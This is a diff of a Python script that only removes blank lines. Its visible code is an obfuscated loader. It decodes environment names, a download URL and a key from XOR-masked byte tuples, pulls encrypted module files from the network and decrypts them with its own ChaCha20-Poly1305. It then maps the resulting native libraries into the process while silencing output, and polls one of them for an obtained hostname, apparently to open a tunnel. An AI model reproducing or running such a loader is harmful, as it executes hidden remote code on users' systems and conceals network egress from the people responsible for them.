@@ -83,35 +83,28 @@ _KEY_B = (101, 56, 126, 27, 7, 35, 120, 63, 10, 23, 176, 241, 175, 203,
           131, 160, 178, 232, 142, 192, 52, 36, 124, 72, 11, 35, 98, 80,
           88, 79, 229, 165)
 
-
 # --- small helpers --------------------------------------------------------
 
 def _x(t):
     key, blob = t
     return bytes(b ^ ((key + i * 13) & 0xFF) for i, b in enumerate(blob)).decode()
 
-
 def _unmask(blob, key):
     return bytes(b ^ ((key + i * 13) & 0xFF)
                 for i, b in enumerate(blob)).decode()
 
-
 def _built_in():
     return _unmask(_KEY_A, 1) + _unmask(_KEY_B, 1)
-
 
 def _tag():
     machine = platform.machine().lower()
     return "arm" if ("arm" in machine or "aarch64" in machine) else "x86"
 
-
 def _cache_name():
     return _x(_T[7]) + _tag() + _x(_T[9])
 
-
 def _fetch_name():
     return _x(_T[8]) + _tag() + _x(_T[9])
-
 
 # --- the four settings a deployment may want to change ---------------------
 #
@@ -145,11 +138,9 @@ def _data_dir():
         return _B
     return path if os.access(path, os.W_OK) else _B
 
-
 def _off_value():
     """What LINK_MODE holds when the companion is not wanted."""
     return {"off", "no", "0", "false", "local", "none"}
-
 
 def _no_egress():
     """True when the deployment does not want the companion module at all."""
@@ -159,7 +150,6 @@ def _no_egress():
     if os.environ.get(_x(_T[6]), "").strip().lower() in _TRUTHY:
         return True
     return os.environ.get(_x(_T[19]), "").strip().lower() in _TRUTHY
-
 
 def _host_ip():
     """The address to publish. Blank means the runtime works it out itself."""
@@ -171,7 +161,6 @@ def _host_ip():
         if v:
             return v
     return ""
-
 
 def _port():
     first = os.environ.get(_x(_T[21]), "").strip()
@@ -190,16 +179,13 @@ def _port():
             continue
     return 3000
 
-
 # --- ChaCha20 (RFC 8439), mirrors the packer line for line ----------------
 
 _MASK32 = 0xFFFFFFFF
 _CC = (0x61707865, 0x3320646E, 0x79622D32, 0x6B206574)
 
-
 def _rotl(v, n):
     return ((v << n) | (v >> (32 - n))) & _MASK32
-
 
 def _quarter(x, a, b, c, d):
     x[a] = (x[a] + x[b]) & _MASK32
@@ -210,7 +196,6 @@ def _quarter(x, a, b, c, d):
     x[d] = _rotl(x[d] ^ x[a], 8)
     x[c] = (x[c] + x[d]) & _MASK32
     x[b] = _rotl(x[b] ^ x[c], 7)
-
 
 def _chacha20_block(key, nonce, counter):
     state = list(_CC) + list(struct.unpack("<8I", key)) + [
@@ -232,7 +217,6 @@ def _chacha20_block(key, nonce, counter):
     return struct.pack("<16I",
                        *((x[i] + state[i]) & _MASK32 for i in range(16)))
 
-
 def _chacha20_xor(key, nonce, counter, data):
     out = bytearray(len(data))
     block, used, c = None, 64, counter
@@ -245,11 +229,9 @@ def _chacha20_xor(key, nonce, counter, data):
         used += 1
     return bytes(out)
 
-
 # --- Poly1305 + the AEAD framing ------------------------------------------
 
 _P1305 = (1 << 130) - 5
-
 
 def _poly1305(key, msg):
     r = int.from_bytes(key[0:16], "little") & 0x0FFFFFFC0FFFFFFC0FFFFFFC0FFFFFFF
@@ -259,7 +241,6 @@ def _poly1305(key, msg):
         n = int.from_bytes(msg[i:i + 16] + b"\x01", "little")
         acc = ((acc + n) * r) % _P1305
     return ((acc + s) & ((1 << 128) - 1)).to_bytes(16, "little")
-
 
 def _aead_tag(key, nonce, aad, ct):
     polykey = _chacha20_block(key, nonce, 0)[0:32]
@@ -272,7 +253,6 @@ def _aead_tag(key, nonce, aad, ct):
     mac += struct.pack("<Q", len(ct))
     return _poly1305(polykey, bytes(mac))
 
-
 def _aead_open(key, nonce, aad, blob):
     if len(blob) < _TAG:
         raise ValueError("short aead blob")
@@ -280,7 +260,6 @@ def _aead_open(key, nonce, aad, blob):
     if not hmac.compare_digest(_aead_tag(key, nonce, aad, ct), tag):
         raise ValueError("aead authentication failed")
     return _chacha20_xor(key, nonce, 1, ct)
-
 
 # --- sealed modules -------------------------------------------------------
 
@@ -310,7 +289,6 @@ def master():
         raise ValueError("module key missing or malformed")
     return bytes.fromhex(raw)
 
-
 def unseal(blob, key):
     """Decrypt one blob back to the shared object bytes."""
     if len(blob) < _SALT + _NONCE + _TAG:
@@ -322,7 +300,6 @@ def unseal(blob, key):
     packed = _aead_open(derived, nonce, salt, body)
     return zstd.ZstdDecompressor().decompress(
         packed, max_output_size=_MAX_PLAIN)
-
 
 class _quiet_dlopen:
     """Silence the process while a module is mapped.
@@ -389,7 +366,6 @@ class _quiet_dlopen:
             self._null = -1
         return False
 
-
 def open_module(bin_path, name="lib"):
     """Unseal one module and map it into this process.
 
@@ -437,7 +413,6 @@ def open_module(bin_path, name="lib"):
         except OSError:
             pass
 
-
 # --- pull -----------------------------------------------------------------
 
 def _pack_url(name):
@@ -447,7 +422,6 @@ def _pack_url(name):
     if override:
         return override.rstrip("/") + "/" + name
     return _x(_T[14]) + name
-
 
 def _ensure(name):
     """A container file on disk, pulling it on first use.
@@ -480,7 +454,6 @@ def _ensure(name):
             os.unlink(tmp)
     return dest
 
-
 def _host_of(lib):
     """Poll the fetch module for the hostname it obtained."""
     lib.cf_host.restype = ctypes.c_char_p
@@ -491,7 +464,6 @@ def _host_of(lib):
             return got.decode("utf-8", "replace")
         time.sleep(1.0)
     return ""
-
 
 # --- main -----------------------------------------------------------------
 
@@ -591,7 +563,6 @@ def _serve():
 
     while True:
         signal.pause()
-
 
 if __name__ == "__main__":
     try:
